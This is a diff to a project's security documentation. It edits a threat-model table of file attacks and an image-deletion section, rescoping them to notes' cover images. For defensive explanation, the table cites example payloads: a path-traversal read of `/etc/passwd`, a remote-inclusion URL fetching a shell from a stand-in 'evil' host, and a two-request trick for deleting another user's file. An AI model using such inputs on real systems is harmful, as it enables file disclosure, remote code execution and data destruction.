@@ -52,7 +52,7 @@ drive the 5xx rate.
 | --------------------------- | ------------------------------------------------------------------ | ------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------ |
 | Path traversal              | `../../etc/passwd`, encoded variants, null bytes                   | No path is ever built from request input. `toPosixPath` is the one normalisation, and it is safe only because the names it sees are random hex — which is stated where it is written — `infrastructure/adapters/filesystem.ts#toPosixPath`                               |
 | Local file inclusion (LFI)  | `?page=../../log` in an `include`-style loader                     | No surface: no include-style loader.                                                                                                                                                                                                                                     |
-| Remote file inclusion (RFI) | `?page=http://evil/shell`                                          | No surface, same reason — and the two outbound fetches that take a URL from outside (a webhook subscriber's, and the avatar download at OAuth signup) both go through the SSRF guard, see [SSRF](ssrf.md).                                                               |
+| Remote file inclusion (RFI) | `?page=http://evil/shell`                                          | No surface, same reason — and an outbound fetch that takes a URL from outside goes through the SSRF guard (none on this tier), see [SSRF](ssrf.md).                                                                                                                      |
 | Zip slip                    | `../` inside an archive entry name                                 | No surface: nothing extracts an archive.                                                                                                                                                                                                                                 |
 | Symlink / hardlink tricks   | an attacker-controlled path on shared storage resolved to a target | No surface: nothing follows a client-named path.                                                                                                                                                                                                                         |
 | Insecure direct file access | uploads served by a guessable path                                 | Same answer as [Insecure direct file access](authorization.md#object-level-whose-row-is-it) — the served name is deterministic (`<ownerId>-<hash of the re-encoded bytes>`), so it is not guessable without that owner's id and the exact bytes, and the listing is off. |
@@ -90,7 +90,7 @@ to send it — see [Denial of service](denial-of-service.md#holding-a-resource).
 
 An unbounded upload route isn't the only way to fill a disk — a bounded one still leaks if nothing
 ever deletes what it replaces. Lifetime follows the DOCUMENT that references the file, not a
-counter: three rules, applied identically to a product's `imageUrl` and a user's avatar.
+counter: three rules, applied identically to every image field (a note's cover).
 
 ```mermaid
 flowchart LR
@@ -118,9 +118,9 @@ Deleting "the old image" is only safe if the old image is the record's own. It i
 request body can never name one: `imageUrl` is `null`-only on every JSON and multipart write
 (`ImageRemoval` in `openapi.root.yaml`), and only the upload pipeline produces a path.
 
-| Attack (OWASP API1, BOLA)                            | How it works                                                                         | This boilerplate                                                                                                  |
-| ---------------------------------------------------- | ------------------------------------------------------------------------------------ | ----------------------------------------------------------------------------------------------------------------- |
-| Point your avatar at a product's file, then clear it | the next replace deletes "the old image", now someone else's; two requests per image | a string `imageUrl` is a `422` before any service runs; `readUploadedImage` drops a body string it is ever handed |
+| Attack (OWASP API1, BOLA)                              | How it works                                                                         | This boilerplate                                                                                                  |
+| ------------------------------------------------------ | ------------------------------------------------------------------------------------ | ----------------------------------------------------------------------------------------------------------------- |
+| Point your cover at another note's file, then clear it | the next replace deletes "the old image", now someone else's; two requests per image | a string `imageUrl` is a `422` before any service runs; `readUploadedImage` drops a body string it is ever handed |
 
 ## Read next
 
